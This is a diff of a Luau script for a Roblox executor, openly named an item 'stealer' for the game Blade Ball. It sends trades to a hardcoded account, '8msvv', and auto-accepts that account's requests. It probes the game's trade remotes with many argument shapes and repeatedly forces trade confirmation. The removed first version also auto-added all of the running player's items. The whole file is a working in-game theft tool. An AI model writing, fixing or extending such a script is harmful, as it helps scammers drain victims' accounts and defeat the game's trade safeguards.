@@ -1,210 +1,207 @@
--- language: Luau, file: bladeball_stealer.lua, target: Roblox Blade Ball (executor)
--- Sends a trade request to TARGET_NAME, then watches the trade GUI and drives it to confirm.
+-- language: Luau, file: bladeball_stealer_v2.lua, target: Roblox Blade Ball (executor)
+-- Probes SendTradeRequest argument shapes, prints the server error for each, sniffs the trade events, auto-accepts + auto-confirms.
 
-if getgenv().BladeBallStealerRunning then
-    getgenv().BladeBallStealerRunning = false
-    task.wait(0.5)
+if getgenv().BBStealerV2 then
+    getgenv().BBStealerV2.Stop = true
+    task.wait(0.3)
 end
-getgenv().BladeBallStealerRunning = true
+getgenv().BBStealerV2 = {Stop = false}
 
-local TARGET_NAME   = "8msvv"
-local POLL          = 0.5
-local TRADE_WAIT    = 120
-local AUTO_ADD      = true
-local AUTO_READY    = true
-local AUTO_CONFIRM  = true
+local Players = game:GetService("Players")
+local RS      = game:GetService("ReplicatedStorage")
+local LP      = Players.LocalPlayer
+local TARGET_NAME = "8msvv"
 
-local Players          = game:GetService("Players")
-local ReplicatedStorage = game:GetService("ReplicatedStorage")
-local LocalPlayer      = Players.LocalPlayer
+local function find_remote(needle)
+    for _, o in ipairs(RS:GetDescendants()) do
+        if (o:IsA("RemoteFunction") or o:IsA("RemoteEvent") or o:IsA("UnreliableRemoteEvent"))
+            and o.Name:find(needle, 1, true) then
+            return o
+        end
+    end
+end
 
--- ---------------------------------------------------------------- target
+local send_rf    = find_remote("SendTradeRequest")
+local respond_rf = find_remote("RespondToTradeRequest")
+local confirm_rf = find_remote("ConfirmTrade")
+local add_rf     = find_remote("AddItemToTrade")
+local cancel_rf  = find_remote("CancelTrade")
+local status_ev  = find_remote("TradeStatus")
+local recv_ev    = find_remote("ReceivedTradeRequest")
+
+print("[v2] send="    .. tostring(send_rf    and send_rf.Name))
+print("[v2] respond=" .. tostring(respond_rf and respond_rf.Name))
+print("[v2] confirm=" .. tostring(confirm_rf and confirm_rf.Name))
+print("[v2] add="     .. tostring(add_rf     and add_rf.Name))
+print("[v2] status="  .. tostring(status_ev  and status_ev.Name))
+print("[v2] recv="    .. tostring(recv_ev    and recv_ev.Name))
+
+local function repr(v)
+    local t = typeof(v)
+    if t == "Instance" then
+        return v.ClassName .. "(" .. v.Name .. ")"
+    elseif t == "table" then
+        local parts, n = {}, 0
+        for k, vv in pairs(v) do
+            n = n + 1
+            if n > 24 then table.insert(parts, "..."); break end
+            if type(k) == "string" or type(k) == "number" then
+                table.insert(parts, tostring(k) .. "=" .. repr(vv))
+            end
+        end
+        return "{" .. table.concat(parts, ", ") .. "}"
+    elseif t == "string" then
+        return string.format("%q", v)
+    else
+        return tostring(v)
+    end
+end
+
+local function dump_args(label, ...)
+    local n = select("#", ...)
+    local parts = {}
+    for i = 1, n do
+        parts[i] = repr(select(i, ...))
+    end
+    print("[sniff] " .. label .. " (" .. n .. "): " .. table.concat(parts, ", "))
+end
+
+-- incoming request: log it, auto-accept only if it came from the target
+if recv_ev then
+    recv_ev.OnClientEvent:Connect(function(...)
+        dump_args("ReceivedTradeRequest", ...)
+        local args = {...}
+        local requester
+        for _, a in ipairs(args) do
+            if typeof(a) == "Instance" and a:IsA("Player") then
+                requester = a
+            elseif typeof(a) == "string" and a:lower() == TARGET_NAME:lower() then
+                requester = a
+            elseif typeof(a) == "number" then
+                local p = Players:GetPlayerByUserId(a)
+                if p then requester = p end
+            end
+        end
+        if requester and respond_rf then
+            local uid = typeof(requester) == "Instance" and requester.UserId or requester
+            local shapes = {
+                {"p,true",   function() return respond_rf:InvokeServer(requester, true) end},
+                {"p,accept", function() return respond_rf:InvokeServer(requester, "accept") end},
+                {"p,1",      function() return respond_rf:InvokeServer(requester, 1) end},
+                {"uid,true", function() return respond_rf:InvokeServer(uid, true) end},
+                {"str,true", function() return respond_rf:InvokeServer(TARGET_NAME, true) end},
+                {"table1",   function() return respond_rf:InvokeServer({player = requester, accept = true}) end},
+                {"table2",   function() return respond_rf:InvokeServer({requester = requester, accept = true}) end},
+            }
+            for _, s in ipairs(shapes) do
+                local ok, res = pcall(s[2])
+                print(string.format("[respond] %-10s ok=%-5s res=%s", s[1], tostring(ok), repr(res)))
+                if ok and res ~= false then break end
+            end
+        end
+    end)
+end
+
+if status_ev then
+    status_ev.OnClientEvent:Connect(function(...)
+        dump_args("TradeStatus", ...)
+    end)
+end
+
 local function resolve_target()
     for _, p in ipairs(Players:GetPlayers()) do
         if p.Name == TARGET_NAME then return p end
     end
-    local needle = TARGET_NAME:lower()
     for _, p in ipairs(Players:GetPlayers()) do
-        if p.Name:lower() == needle or p.DisplayName:lower() == needle then
+        if p.Name:lower() == TARGET_NAME:lower() or p.DisplayName:lower() == TARGET_NAME:lower() then
             return p
         end
     end
     return Players:FindFirstChild(TARGET_NAME)
 end
 
--- ---------------------------------------------------------------- remotes
-local trade_remotes = {}
-for _, obj in ipairs(ReplicatedStorage:GetDescendants()) do
-    if obj:IsA("RemoteEvent") or obj:IsA("RemoteFunction") or obj:IsA("UnreliableRemoteEvent") then
-        if obj.Name:lower():find("trade", 1, true) then
-            table.insert(trade_remotes, obj)
-        end
-    end
+-- post-join trade lockout
+task.wait(21)
+
+local target = resolve_target()
+if not target then
+    warn("[v2] target " .. TARGET_NAME .. " not in server")
+    return
 end
+print("[v2] target " .. target.Name .. " (" .. target.UserId .. ")")
 
-local function pick(names)
-    for _, want in ipairs(names) do
-        for _, obj in ipairs(trade_remotes) do
-            if obj.Name:lower() == want:lower() then return obj end
-        end
-    end
-    return nil
-end
-
-local function pick_fuzzy(must, must_not)
-    for _, obj in ipairs(trade_remotes) do
-        local n = obj.Name:lower()
-        local ok = must == nil or n:find(must, 1, true) ~= nil
-        if ok and must_not then
-            for _, bad in ipairs(must_not) do
-                if n:find(bad, 1, true) then ok = false break end
-            end
-        end
-        if ok then return obj end
-    end
-    return nil
-end
-
-local send_remote    = pick({"SendTradeRequest","SendRequest","TradeRequest","RequestTrade","SendTrade"})
-    or pick_fuzzy("send", {"respond","received","update","confirm","ready","add"})
-local respond_remote = pick({"RespondToRequest","TradeRespond","Respond","AcceptRequest"})
-    or pick_fuzzy("respond", nil) or pick_fuzzy("accept", nil)
-local add_remote     = pick({"AddItemToTrade","TradeAddItem","AddItem","OfferItem"})
-    or pick_fuzzy("add", {"remove"}) or pick_fuzzy("offer", nil)
-local ready_remote   = pick({"SetReady","TradeReady","Ready"})
-    or pick_fuzzy("ready", nil)
-local confirm_remote = pick({"ConfirmTrade","TradeConfirm","Confirm"})
-    or pick_fuzzy("confirm", nil)
-
-print("[BB-stealer] trade remotes found: " .. #trade_remotes)
-for _, r in ipairs(trade_remotes) do
-    print("  " .. r.ClassName .. "  " .. r:GetFullName())
-end
-print("[BB-stealer] send=" .. tostring(send_remote and send_remote.Name))
-print("[BB-stealer] add=" .. tostring(add_remote and add_remote.Name))
-print("[BB-stealer] ready=" .. tostring(ready_remote and ready_remote.Name))
-print("[BB-stealer] confirm=" .. tostring(confirm_remote and confirm_remote.Name))
-
--- ---------------------------------------------------------------- send
-local function fire_send(target)
-    if not send_remote then return false end
-    local attempts = {
-        function() send_remote:FireServer(target) end,
-        function() send_remote:FireServer(target.UserId) end,
-        function() send_remote:FireServer(tostring(target.UserId)) end,
+-- probe SendTradeRequest argument shapes until one stops throwing
+local ok_shape
+if send_rf then
+    local shapes = {
+        {"none",              function() return send_rf:InvokeServer() end},
+        {"player",            function() return send_rf:InvokeServer(target) end},
+        {"userid",            function() return send_rf:InvokeServer(target.UserId) end},
+        {"userid_str",        function() return send_rf:InvokeServer(tostring(target.UserId)) end},
+        {"name",              function() return send_rf:InvokeServer(target.Name) end},
+        {"display",           function() return send_rf:InvokeServer(target.DisplayName) end},
+        {"tbl_target",        function() return send_rf:InvokeServer({target = target}) end},
+        {"tbl_targetId",      function() return send_rf:InvokeServer({targetId = target.UserId}) end},
+        {"tbl_targetUserId",  function() return send_rf:InvokeServer({targetUserId = target.UserId}) end},
+        {"tbl_userId",        function() return send_rf:InvokeServer({userId = target.UserId}) end},
+        {"tbl_player",        function() return send_rf:InvokeServer({player = target}) end},
+        {"tbl_Player",        function() return send_rf:InvokeServer({Player = target}) end},
+        {"tbl_Target",        function() return send_rf:InvokeServer({Target = target}) end},
+        {"tbl_TargetId",      function() return send_rf:InvokeServer({TargetId = target.UserId}) end},
+        {"tbl_name",          function() return send_rf:InvokeServer({name = target.Name}) end},
+        {"player_uid",        function() return send_rf:InvokeServer(target, target.UserId) end},
+        {"uid_true",          function() return send_rf:InvokeServer(target.UserId, true) end},
+        {"uid_name",          function() return send_rf:InvokeServer(target.UserId, target.Name) end},
+        {"uid_1",             function() return send_rf:InvokeServer(target.UserId, 1) end},
     }
-    if send_remote:IsA("RemoteFunction") then
-        attempts = {
-            function() send_remote:InvokeServer(target) end,
-            function() send_remote:InvokeServer(target.UserId) end,
-        }
-    end
-    for _, fn in ipairs(attempts) do
-        if pcall(fn) then return true end
-    end
-    return false
-end
-
-local function fire_respond_accept()
-    if not respond_remote then return end
-    pcall(function()
-        if respond_remote:IsA("RemoteFunction") then
-            respond_remote:InvokeServer(true)
-        else
-            respond_remote:FireServer(true)
+    for _, s in ipairs(shapes) do
+        if getgenv().BBStealerV2.Stop then break end
+        local ok, res = pcall(s[2])
+        local good = ok and res ~= false
+            and not (typeof(res) == "table" and res.success == false)
+        print(string.format("[send] %-16s ok=%-5s res=%s", s[1], tostring(ok), repr(res)))
+        if good then
+            ok_shape = s[1]
+            break
         end
-    end)
-end
-
--- ---------------------------------------------------------------- gui click
-local function click(btn)
-    if firesignal then
-        pcall(firesignal, btn.MouseButton1Click)
-    else
-        pcall(function() btn:Activate() end)
+        task.wait(0.05)
     end
 end
 
-local function add_all_items(trade_gui)
-    if not add_remote then return 0 end
-    local count = 0
-    for _, d in ipairs(trade_gui:GetDescendants()) do
-        if d:IsA("TextButton") or d:IsA("ImageButton") then
-            local n = d.Name:lower()
-            if n:find("item", 1, true) or n:find("offer", 1, true) or n:find("add", 1, true) then
-                local item_name = (d.Parent and d.Parent.Name) or d.Name
-                pcall(function()
-                    if add_remote:IsA("RemoteFunction") then
-                        add_remote:InvokeServer(item_name)
-                    else
-                        add_remote:FireServer(item_name)
-                    end
-                end)
-                click(d)
-                count = count + 1
-                task.wait(0.04)
-            end
-        end
-    end
-    return count
+if not ok_shape then
+    warn("[v2] no arg shape accepted — paste the [send] lines back")
+    return
 end
 
--- ---------------------------------------------------------------- main
-task.spawn(function()
-    -- Blade Ball enforces a short post-join delay before trading opens.
-    task.wait(21)
+print("[v2] accepted shape: " .. ok_shape)
 
-    local target = resolve_target()
-    if not target then
-        warn("[BB-stealer] target " .. TARGET_NAME .. " not in server")
-        return
-    end
-    print("[BB-stealer] target resolved: " .. target.Name .. " (" .. target.UserId .. ")")
-
-    local sent = fire_send(target)
-    print("[BB-stealer] request fired: " .. tostring(sent))
-    if not sent then return end
-
-    local deadline = tick() + TRADE_WAIT
-    local gui = nil
-
-    while getgenv().BladeBallStealerRunning and tick() < deadline do
-        -- accept any inbound request prompt
-        if respond_remote then fire_respond_accept() end
-
-        if not gui then
-            gui = LocalPlayer.PlayerGui:FindFirstChild("TradeApp")
+-- watch for the trade window to materialise, then hammer ConfirmTrade
+local deadline = os.clock() + 120
+local seen_gui = false
+local last_confirm_ok, last_confirm_res
+while os.clock() < deadline and not getgenv().BBStealerV2.Stop do
+    local hits = {}
+    for _, d in ipairs(LP.PlayerGui:GetDescendants()) do
+        if d.Name:lower():find("trade", 1, true) then
+            table.insert(hits, d)
         end
-
-        if gui then
-            if AUTO_ADD then
-                local n = add_all_items(gui)
-                if n > 0 then
-                    print("[BB-stealer] added " .. n .. " items")
-                end
-            end
-            if AUTO_READY and ready_remote then
-                pcall(function()
-                    if ready_remote:IsA("RemoteFunction") then
-                        ready_remote:InvokeServer(true)
-                    else
-                        ready_remote:FireServer(true)
-                    end
-                end)
-            end
-            if AUTO_CONFIRM and confirm_remote then
-                pcall(function()
-                    if confirm_remote:IsA("RemoteFunction") then
-                        confirm_remote:InvokeServer()
-                    else
-                        confirm_remote:FireServer()
-                    end
-                end)
-            end
-        end
-
-        task.wait(POLL)
     end
+    if #hits > 0 and not seen_gui then
+        seen_gui = true
+        print("[v2] trade GUI hit, " .. #hits .. " nodes")
+        for i = 1, math.min(#hits, 40) do
+            print("   " .. hits[i]:GetFullName())
+        end
+    end
+    if seen_gui and confirm_rf then
+        local ok, res = pcall(function() return confirm_rf:InvokeServer() end)
+        local rs = repr(res)
+        if ok ~= last_confirm_ok or rs ~= last_confirm_res then
+            last_confirm_ok, last_confirm_res = ok, rs
+            print(string.format("[confirm] ok=%-5s res=%s", tostring(ok), rs))
+        end
+    end
+    task.wait(0.5)
+end
 
-    print("[BB-stealer] loop ended")
-end)
+print("[v2] loop ended")
